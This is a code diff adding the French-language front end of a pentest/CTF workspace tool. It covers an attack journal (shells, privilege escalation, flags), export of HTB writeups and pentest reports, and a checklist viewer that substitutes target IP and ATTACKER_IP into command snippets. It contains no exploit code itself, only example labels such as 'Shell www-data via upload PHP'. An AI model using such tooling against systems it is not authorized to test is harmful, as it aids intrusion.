+  cracked: ["🔓", "Mot de passe cassé"], user: ["👤", "Utilisateur"], vuln: ["⚠", "Vulnérabilité"],
+  pin: ["📌", "Extrait"], note: ["📝", "Note"], foothold: ["🚪", "Accès obtenu"], privesc: ["👑", "Élévation"],
+  flag: ["🏁", "Flag"],
+};
+const J_MANUAL = ["note", "foothold", "privesc", "vuln", "flag"];
+const J_FILTERS = {
+  "": ["Tout", null], mine: ["Mes entrées", ["note", "pin", "foothold", "privesc", "vuln", "flag"]],
+  jobs: ["Commandes", ["job"]], found: ["Trouvailles", ["port", "cred", "cracked", "user", "vuln"]],
+};
+const J_PLACEHOLDER = {
+  note: ["Ce que tu as compris, une piste…", "Détails, commande, extrait… (facultatif)"],
+  foothold: ["Shell www-data via upload PHP", "Commande ou payload utilisé (facultatif)"],
+  privesc: ["root via sudo vim", "Commande utilisée (facultatif)"],
+  vuln: ["Upload sans contrôle d'extension", "Preuve, requête, extrait… (facultatif)"],
+  flag: ["user.txt", "Valeur du flag"],
+};
+const J = { kind: "note", text: "", detail: "", phase: "", filter: "", style: "htb", flags: false,
+  open: new Set(), edit: null, preview: null, showFlag: new Set() };
+
+const jWhen = (ts) => {
+  const d = new Date(ts * 1000), today = new Date().toDateString() === d.toDateString();
+  const hm = d.toLocaleTimeString("fr-FR", { hour: "2-digit", minute: "2-digit" });
+  return today ? hm : `${d.toLocaleDateString("fr-FR", { day: "2-digit", month: "2-digit" })} ${hm}`;
+};
+
+async function pinConsole() {
+  if (!S.job) return toast("Sélectionne d'abord un job", true);
+  const sel = window.getSelection();
+  let text = "";
+  if (sel && !sel.isCollapsed && $("#console").contains(sel.anchorNode)) text = sel.toString();
+  else {
+    const { out, total } = visibleLines();
+    if (out.length < total) text = out.slice(0, 300).map(([l]) => l.plain).join("\n");
+  }
+  text = text.replace(/\s+$/, "");
+  if (!text.trim()) return toast("Sélectionne des lignes dans la console (ou filtre-la), puis épingle", true);
+  try {
+    await api(`/api/workspaces/${S.ws}/journal`, { method: "POST", body: { kind: "pin", job: S.job, detail: text.slice(0, 50000) } });
+    toast("📌 Épinglé dans le journal"); await refreshState();
+  } catch (e) { toast(e.message, true); }
+}
+
+async function addJournal() {
+  if (!J.text.trim() && !J.detail.trim()) return toast("Écris au moins un titre", true);
+  try {
+    await api(`/api/workspaces/${S.ws}/journal`, { method: "POST",
+      body: { kind: J.kind, text: J.text.trim(), detail: J.detail, phase: J.phase } });
+    J.text = ""; J.detail = ""; toast("Ajouté au journal"); await refreshState();
+  } catch (e) { toast(e.message, true); }
+}
+
+async function loadWriteup(style) {
+  return api(`/api/workspaces/${S.ws}/writeup.md?style=${style}&flags=${J.flags}`);
+}
+
+function journalBlock() {
+  const entries = [...(S.state.journal || [])].sort((a, b) => b.ts - a.ts);
+  const phases = S.reg.phases;
+
+  // ── Ajouter une entrée
+  const kindSel = h("select", { onchange: (e) => { J.kind = e.target.value; render(); } },
+    J_MANUAL.map((k) => h("option", { value: k, selected: k === J.kind }, `${J_KINDS[k][0]} ${J_KINDS[k][1]}`)));
+  const phaseSel = h("select", { title: "Section du writeup", onchange: (e) => { J.phase = e.target.value; } },
+    h("option", { value: "" }, J.kind === "foothold" ? "Phase : Accès initial" : J.kind === "privesc" ? "Phase : Post-exploitation" : "Phase : aucune"),
+    Object.entries(phases).map(([id, label]) => h("option", { value: id, selected: id === J.phase }, label)));
+  const [ph1, ph2] = J_PLACEHOLDER[J.kind];
+  const text = h("input", { class: "grow j-text", value: J.text, placeholder: ph1, maxlength: 500, autocomplete: "off",
+    oninput: (e) => { J.text = e.target.value; }, onkeydown: (e) => { if (e.key === "Enter") addJournal(); } });
+  const detail = h("textarea", { rows: J.kind === "flag" ? 1 : 3, placeholder: ph2, spellcheck: "false",
+    oninput: (e) => { J.detail = e.target.value; } });
+  detail.value = J.detail;
+  const quick = (kind, label, txt) => h("button", { class: "chip", onclick: () => {
+    J.kind = kind; J.text = txt; render(); const t = $("#extra .j-text"); if (t) { t.focus(); t.select(); } } }, label);
+  const addPanel = h("div", { class: "panel" }, h("h3", {}, "Ajouter au journal"),
+    h("div", { class: "row left wrap" }, quick("foothold", "🚪 J'ai un shell", ""), quick("privesc", "👑 Je suis root / admin", ""),
+      quick("flag", "🏁 user.txt", "user.txt"), quick("flag", "🏁 root.txt", "root.txt"), quick("vuln", "⚠ Vulnérabilité", "")),
+    h("div", { class: "row left" }, kindSel, text, phaseSel),
+    detail,
+    h("div", { class: "row left" }, h("button", { onclick: addJournal }, "Ajouter"),
+      h("span", { class: "muted small" }, "Astuce : sélectionne des lignes dans la console et clique sur « 📌 Épingler » pour garder une preuve.")));
+
+  // ── Export
+  const styleSeg = h("div", { class: "seg" }, [["htb", "Writeup HTB"], ["pentest", "Rapport de pentest"]].map(([id, label]) =>
+    h("button", { class: `seg-btn${J.style === id ? " active ctf" : ""}`, onclick: () => { J.style = id; if (J.preview) J.preview = null; render(); } }, label)));
+  const exportPanel = h("div", { class: "panel" }, h("h3", {}, "Exporter"),
+    h("div", { class: "row left wrap" }, styleSeg,
+      h("label", { class: "chk" }, h("input", { type: "checkbox", checked: J.flags, onchange: (e) => { J.flags = e.target.checked; J.preview = null; render(); } }), "Inclure les flags en clair"),
+      h("div", { class: "grow" }),
+      h("button", { class: "ghost", onclick: async () => {
+        try { J.preview = J.preview ? null : await loadWriteup(J.style); render(); } catch (e) { toast(e.message, true); } } }, J.preview ? "Fermer l'aperçu" : "Aperçu"),
+      h("button", { class: "ghost", onclick: async () => { try { copy(await loadWriteup(J.style)); } catch (e) { toast(e.message, true); } } }, "Copier"),
+      h("button", { onclick: () => download(`/api/workspaces/${S.ws}/writeup.md?style=${J.style}&flags=${J.flags}`,
+        `${S.ws}-${J.style === "htb" ? "writeup" : "rapport"}.md`) }, "Télécharger .md")),
+    h("p", { class: "muted small" }, J.style === "htb"
+      ? "Résumé, puis une section par phase avec les commandes exactes, les extraits épinglés et tes notes, les flags et la chronologie."
+      : "Périmètre, synthèse, constats (CVE confirmées, mots de passe faibles, descriptions piégées, vulnérabilités notées) avec recommandations, déroulé technique et annexes."),
+    J.preview ? h("pre", { class: "preview j-preview" }, J.preview) : null);
+
+  // ── Chronologie
+  const want = J_FILTERS[J.filter][1];
+  const shown = entries.filter((e) => !want || want.includes(e.kind));
+  const filters = h("div", { class: "row left wrap" }, Object.entries(J_FILTERS).map(([id, [label]]) =>
+    h("button", { class: `chip${J.filter === id ? " on" : ""}`, onclick: () => { J.filter = id; render(); } }, label)),
+    h("div", { class: "grow" }), h("span", { class: "muted small" }, `${shown.length} entrée(s)`));
+
+  const del = async (e) => {
+    if (!confirmInline({ id: e.id, user: "cette entrée" })) return;
+    await api(`/api/workspaces/${S.ws}/journal/${e.id}`, { method: "DELETE" }); await refreshState();
+  };
+  const saveEdit = async (e, t, d) => {
+    try { await api(`/api/workspaces/${S.ws}/journal/${e.id}`, { method: "PATCH", body: { text: t, detail: d } }); J.edit = null; await refreshState(); }
+    catch (err) { toast(err.message, true); }
+  };
+  const item = (e) => {
+    const [icon, label] = J_KINDS[e.kind] || ["•", e.kind];
+    if (J.edit === e.id) {
+      const t = h("input", { value: e.text, class: "grow" });
+      const d = h("textarea", { rows: 4 }); d.value = e.detail;
+      return h("li", { class: `j-item k-${e.kind}` }, h("span", { class: "j-time" }, jWhen(e.ts)),
+        h("div", { class: "grow" }, h("div", { class: "row left" }, t), d,
+          h("div", { class: "row left" }, h("button", { class: "small", onclick: () => saveEdit(e, t.value, d.value) }, "Enregistrer"),
+            h("button", { class: "small ghost", onclick: () => { J.edit = null; render(); } }, "Annuler"))));
+    }
+    const long = e.detail && e.detail.split("\n").length > 8;
+    const open = J.open.has(e.id);
+    let detail = null;
+    if (e.kind === "flag" && e.detail) {
+      const vis = J.showFlag.has(e.id);
+      detail = h("code", { class: "j-flag", title: "Afficher / masquer", onclick: () => { vis ? J.showFlag.delete(e.id) : J.showFlag.add(e.id); render(); } },
+        vis ? e.detail : "•".repeat(12));
+    } else if (e.kind === "job") {
+      detail = h("div", {}, e.detail ? h("div", { class: "muted small" }, e.detail) : null,
+        e.command ? h("div", { class: "n-body" }, h("code", {}, e.command), h("button", { class: "ghost small", onclick: () => copy(e.command) }, "Copier")) : null);
+    } else if (e.detail) {
+      const txt = long && !open ? e.detail.split("\n").slice(0, 8).join("\n") + "\n…" : e.detail;
+      detail = h("div", {}, h("pre", { class: "j-detail" }, txt),
+        long ? h("button", { class: "ghost small", onclick: () => { open ? J.open.delete(e.id) : J.open.add(e.id); render(); } }, open ? "Réduire" : "Tout voir") : null);
+    }
+    const job = e.job ? S.jobs.find((j) => j.id === e.job) : null;
+    return h("li", { class: `j-item k-${e.kind}${e.status === "failed" ? " failed" : ""}` },
+      h("span", { class: "j-time", title: new Date(e.ts * 1000).toLocaleString("fr-FR") }, jWhen(e.ts)),
+      h("span", { class: "j-icon", title: label }, icon),
+      h("div", { class: "grow" },
+        h("div", { class: "j-title" }, h("strong", {}, e.text),
+          e.status === "failed" ? h("span", { class: "badge warn" }, "échec") : null,
+          e.status === "cancelled" ? h("span", { class: "badge" }, "arrêté") : null,
+          e.phase ? h("span", { class: "badge" }, phases[e.phase] || e.phase) : null,
+          job ? h("a", { href: "#", class: "small", onclick: (ev) => { ev.preventDefault(); selectJob(job.id); } }, "console") : null),
+        detail),
+      e.kind === "start" ? null : h("span", { class: "j-actions" },
+        h("button", { class: "ghost small", title: "Modifier", onclick: () => { J.edit = e.id; render(); } }, "✎"),
+        h("button", { class: "ghost small", title: "Supprimer (double clic)", onclick: () => del(e) }, "✕")));
+  };
+
+  const st = S.state;
+  const has = (k) => entries.some((e) => e.kind === k);
+  const span = entries.length > 1 ? Math.round((entries[0].ts - entries[entries.length - 1].ts) / 60) : 0;
+  const summary = h("div", { class: "row left wrap small" },
+    h("span", { class: `chip${has("foothold") ? " on" : ""}` }, "🚪 Accès"), h("span", { class: `chip${has("privesc") ? " on" : ""}` }, "👑 Root / admin"),
+    h("span", { class: "chip" }, `🏁 ${entries.filter((e) => e.kind === "flag").length} flag(s)`),
+    h("span", { class: "muted" }, `${entries.filter((e) => e.kind === "job").length} commande(s) · ${span >= 60 ? `${Math.floor(span / 60)} h ${String(span % 60).padStart(2, "0")}` : `${span} min`} depuis le début · ${st.target}`));
+
+  return h("div", {}, addPanel, exportPanel,
+    h("div", { class: "panel" }, h("h3", {}, "Journal de bord"), summary, filters,
+      shown.length ? h("ul", { class: "journal" }, shown.slice(0, 400).map(item))
+        : h("p", { class: "muted" }, "Rien ici pour l'instant : lance un outil, épingle une ligne de console ou ajoute une note.")));
+}
+
+// ── Pense-bête ────────────────────────────────────────────────────────────────
+const N = { doc: localStorage.getItem("chocodoc") || "checklist-machine", data: null, relevant: true, q: "", fill: true, open: new Set(), hideDone: false };
+
+function fillVars(text) {
+  if (!N.fill) return text;
+  const st = S.state;
+  const vars = { IP: st.target, DC: st.target, DOMAIN: st.domain, URL: st.urls[0] || "", WL: "/usr/share/seclists" };
+  let out = text.replace(/\$\{?(IP|DC|DOMAIN|URL|WL)\}?\b/g, (m, k) => vars[k] || m);
+  const lh = st.lhost || S.lhost;
+  if (lh) out = out.replace(/\bATTACKER_IP\b/g, lh);
+  return out;
+}
+
+async function checkItem(it, checked) {
+  try {
+    await api(`/api/workspaces/${S.ws}/docs/${N.doc}/items/${it.id}`, { method: "PUT", body: { checked } });
+    it.checked = checked; renderNotes();
+  } catch (e) { toast(e.message, true); }
+}
+
+function notesBlock() {
+  const box = h("div", { id: "notes" }, h("p", { class: "muted" }, "Chargement…"));
+  (async () => {
+    try {
+      if (!S.docs.length) S.docs = await api("/api/docs");
+      if (!S.docs.some((d) => d.id === N.doc) && S.docs.length) N.doc = S.docs[0].id;
+      N.data = await api(`/api/workspaces/${S.ws}/docs/${N.doc}`);
+      renderNotes();
+    } catch (e) { box.replaceChildren(h("p", { class: "error" }, e.message)); }
+  })();
+  return box;
+}
+
+const isDone = (it) => it.checked || it.auto_done.length > 0;
+
+function renderNotes() {
+  const box = $("#notes"); if (!box || !N.data) return;
+  const d = N.data;
+  const q = N.q.toLowerCase();
+  const all = d.sections.flatMap((s) => s.items);
+  const done = all.filter(isDone).length;
+  const pct = all.length ? Math.round((100 * done) / all.length) : 0;
+
+  const docSel = h("select", { onchange: (e) => { N.doc = e.target.value; localStorage.setItem("chocodoc", N.doc); render(); } },
+    S.docs.map((x) => h("option", { value: x.id, selected: x.id === N.doc }, `${x.title}${x.custom ? " (perso)" : ""}`)));
+  const search = h("input", { placeholder: "Chercher (kerberoast, smb, sqli…)", value: N.q, autocomplete: "off" });
+  search.oninput = () => { N.q = search.value; clearTimeout(search._t); search._t = setTimeout(() => { renderNotes(); const s = $("#notes .n-search"); if (s) { s.focus(); s.setSelectionRange(s.value.length, s.value.length); } }, 200); };
+  search.classList.add("n-search");
+  const opt = (key, label) => h("label", { class: "chk" }, h("input", { type: "checkbox", checked: N[key], onchange: (e) => { N[key] = e.target.checked; renderNotes(); } }), label);
+
+  const hiddenSecs = d.sections.filter((s) => !s.relevant).length;
+  const head = h("div", { class: "panel" },
+    h("div", { class: "row left wrap" }, docSel, h("div", { class: "grow" }), search),
+    h("div", { class: "progress" }, h("div", { style: `width:${pct}%` })),
+    h("div", { class: "row left wrap small" }, h("strong", {}, `${done}/${all.length} cases (${pct} %)`),
+      opt("relevant", `Seulement les sections utiles${hiddenSecs ? ` (${hiddenSecs} masquées)` : ""}`),
+      opt("hideDone", "Masquer ce qui est fait"), opt("fill", "Remplir $IP, $DOMAIN, $URL…"),
+      h("button", { class: "ghost small", onclick: () => { const anyOpen = N.open.size > 0; N.open = anyOpen ? new Set() : new Set(d.sections.map((s) => s.id)); renderNotes(); } }, "Tout ouvrir / fermer")));
+
+  const secs = d.sections.filter((s) => s.items.length && (!N.relevant || s.relevant || q)).map((s) => {
+    let items = s.items;
+    if (q) items = items.filter((it) => `${s.title} ${s.parent} ${it.label} ${it.note} ${it.body}`.toLowerCase().includes(q));
+    if (N.hideDone) items = items.filter((it) => !isDone(it));
+    if (!items.length) return null;
+    const sdone = s.items.filter(isDone).length;
+    const open = q || N.open.has(s.id);
+    const tags = [s.ports.length ? s.ports.join(",") : null, s.web ? "web" : null].filter(Boolean).join(" · ");
+    return h("div", { class: `n-sec${sdone === s.items.length ? " complete" : ""}${s.level === 3 ? " sub" : ""}` },
+      h("div", { class: "n-head", onclick: () => { N.open.has(s.id) ? N.open.delete(s.id) : N.open.add(s.id); renderNotes(); } },
+        h("span", { class: "caret" }, open ? "▾" : "▸"),
+        h("strong", { class: "grow" }, s.parent ? h("span", { class: "muted" }, `${s.parent} › `) : null, s.title),
+        tags ? h("span", { class: "badge" }, tags) : null,
+        h("span", { class: "n-count" }, `${sdone}/${s.items.length}`)),
+      open && s.text ? h("p", { class: "n-text" }, s.text) : null,
+      open ? h("ul", { class: "n-items" }, items.map((it) => {
+        const body = fillVars(it.body);
+        return h("li", { class: isDone(it) ? "done" : "" },
+          h("input", { type: "checkbox", checked: isDone(it), title: it.auto_done.length && !it.checked ? "Fait par ChocoScan" : "",
+            onchange: (e) => checkItem(it, e.target.checked) }),
+          h("div", { class: "grow" },
+            h("div", {}, it.label, it.auto_done.length ? h("span", { class: "badge auto", title: "Outil déjà lancé depuis ChocoScan" }, `fait par ChocoScan (${it.auto_done.join(", ")})`) : null),
+            it.note ? h("div", { class: "n-note" }, fillVars(it.note)) : null,
+            body ? h("div", { class: "n-body" }, h("code", {}, body), h("button", { class: "ghost small", onclick: () => copy(body) }, "Copier")) : null));
+      })) : null);
+  }).filter(Boolean);
+
+  box.replaceChildren(head, ...(secs.length ? secs : [h("p", { class: "muted" }, q ? "Aucune case ne correspond." : "Tout est fait ici 🎉")]),
+    h("p", { class: "muted small" }, "Ajoute tes propres pense-bêtes en Markdown dans ~/.chocoscan/docs/ (même format : ## section, - [ ] titre :: commande)."));
+}
+
+// ── Démarrage ─────────────────────────────────────────────────────────────────
+async function init() {
+  if (!TOKEN) {
+    document.body.replaceChildren(h("div", { class: "empty" }, h("h2", {}, "Jeton manquant"),
+      h("p", {}, "Ouvre l'URL complète affichée dans le terminal au lancement de « chocoscan gui »."))); return;
+  }
+  try { S.reg = await api("/api/tools"); } catch (e) {
+    document.body.replaceChildren(h("div", { class: "empty" }, h("h2", {}, "Accès refusé"), h("p", {}, e.message))); return;
+  }
+  S.lhost = S.reg.lhost;
+  $("#ws-select").onchange = (e) => openWorkspace(e.target.value);
+  $("#ws-new").onclick = $("#ws-new-2").onclick = newWorkspaceDialog;
+  $("#console-stop").onclick = () => api(`/api/workspaces/${S.ws}/jobs/${S.job}`, { method: "DELETE" });
+  $("#flt").oninput = scheduleConsole;
+  $("#flt-imp").onchange = $("#flt-inv").onchange = renderConsole;
+  $("#flt-pin").onclick = pinConsole;
+  $("#flt-copy").onclick = () => copy(visibleLines().out.map(([l]) => l.plain).join("\n"));
+  $("#stdin-form").onsubmit = (e) => {
+    e.preventDefault();
+    sock.send(JSON.stringify({ type: "stdin", job: S.job, data: $("#stdin").value + "\n" }));
+    $("#stdin").value = "";
+  };
+  document.querySelectorAll("#tool-tabs .tab").forEach((b) => (b.onclick = () => showPane(b.dataset.pane)));
+  $("#tool-close").onclick = () => $("#dlg-tool").close();
+  $("#pane-create").onsubmit = submitTool;
+  $("#pane-create").elements.cmd.oninput = updateVars;
+  $("#pane-import").onsubmit = submitImport;
+  $("#gh-form").onsubmit = analyzeRepo;
+  connect();
+  await loadWorkspaces();
+}
+init();
